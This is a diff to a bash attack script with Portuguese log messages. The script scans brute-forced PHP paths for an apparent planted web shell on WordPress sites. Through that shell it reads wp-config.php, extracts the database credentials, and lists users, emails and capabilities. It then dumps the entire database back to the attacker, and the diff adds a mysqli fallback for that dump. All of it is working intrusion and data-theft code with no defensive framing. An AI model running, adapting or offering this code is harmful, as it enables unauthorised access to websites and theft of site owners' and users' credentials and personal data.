@@ -50,7 +50,7 @@ sweep_phase(){ # $1=pfx | rc: 0=HIT 1=esgotou slice 2=orcamento estourado
     (( SECONDS > TBUDGET )) && { log "phase $pfx: orcamento de tempo estourado"; return 2; }
     local end=$(( n + BATCH - 1 )); (( end > TO )) && end=$TO
     : > "$OUT/b.txt"
-    local i; for (( i=n; i<=end; i++ )); do printf '%s%05x.php/\n' "$pfx" "$i" >> "$OUT/b.txt"; done
+    local i; for (( i=n; i<=end; i++ )); do printf '%s%05x.php/\n' "$FORMS$pfx" "$i" >> "$OUT/b.txt"; done
     local t0=$SECONDS
     probe_batch "$OUT/b.txt" > "$OUT/res.txt"
     local dt=$(( SECONDS - t0 ))
@@ -94,7 +94,13 @@ if [[ -n "$HIT_URL" ]]; then
 W=$(find ~ /home -maxdepth 5 -name wp-config.php 2>/dev/null | head -1); echo "WPCONFIG=$W"; H=$(grep DB_HOST $W|cut -d"'" -f4); U=$(grep DB_USER $W|cut -d"'" -f4); P=$(grep DB_PASSWORD $W|cut -d"'" -f4); D=$(grep DB_NAME $W|cut -d"'" -f4); T=$(grep table_prefix $W|sed "s/.*'\([^']*\)'.*/\1/"); echo "HOST=$H USER=$U DB=$D PREFIX=$T"; echo "== TABLES =="; mysql -h"$H" -u"$U" -p"$P" "$D" -e "SHOW TABLES;"; echo "== COUNTS =="; for t in $(mysql -h"$H" -u"$U" -p"$P" -N "$D" -e "SHOW TABLES;"); do printf "%s\t" "$t"; mysql -h"$H" -u"$U" -p"$P" -N "$D" -e "SELECT COUNT(*) FROM \`$t\`;"; done; echo "== USERS+CAPS =="; mysql -h"$H" -u"$U" -p"$P" "$D" -e "SELECT ID,user_login,user_email,user_registered FROM ${T}users; SELECT um.user_id,u.user_login,um.meta_value FROM ${T}usermeta um JOIN ${T}users u ON u.ID=um.user_id WHERE um.meta_key LIKE '%capabilities%';"; echo "== DUMP =="; mysqldump -h"$H" -u"$U" -p"$P" --single-transaction --quick --skip-comments --skip-add-locks "$D"; echo "== END =="
 CEOF
   curl -s -G --max-time 300 -A "$UA" "$HIT_URL" --data-urlencode "c@$OUT/dumpcmd.txt" -o "$OUT/dump_raw.txt"
-  log "dump concluido: $(wc -c < "$OUT/dump_raw.txt") bytes"
+  log "dump ?c= concluido: $(wc -c < "$OUT/dump_raw.txt") bytes"
+  if ! grep -q "== DUMP ==" "$OUT/dump_raw.txt" 2>/dev/null; then
+    log "dump ?c= sem == DUMP == (shell_exec/mysql ausentes?) -> fallback mysqli ?d=1"
+    curl -s -G --max-time 300 -A "$UA" "$HIT_URL" --data-urlencode "d=1" -o "$OUT/dump_mysqli.txt"
+    cp "$OUT/dump_mysqli.txt" "$OUT/dump_raw.txt"
+    log "dump mysqli (fallback): $(wc -c < "$OUT/dump_mysqli.txt") bytes"
+  fi
   {
     echo "## RVG HIT (slice $SLICE) - $HIT_URL"
     echo '```'
